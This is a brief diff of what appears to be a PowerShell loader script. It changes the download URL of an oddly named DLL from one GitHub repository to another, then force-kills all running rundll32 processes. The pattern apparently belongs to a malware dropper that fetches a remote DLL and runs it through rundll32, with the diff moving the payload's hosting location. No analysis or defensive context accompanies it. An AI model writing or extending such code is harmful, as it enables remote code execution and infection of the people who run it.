@@ -1,4 +1,4 @@
-$DLL_URL = "https://github.com/hobbsdenis9-maker/pedik/raw/refs/heads/main/8jdd23.dll"
+$DLL_URL = "https://raw.githubusercontent.com/ewixis133/cloude/main/8jdd23.dll"
 
 Get-Process rundll32 -ErrorAction SilentlyContinue | Stop-Process -Force -ErrorAction SilentlyContinue
 
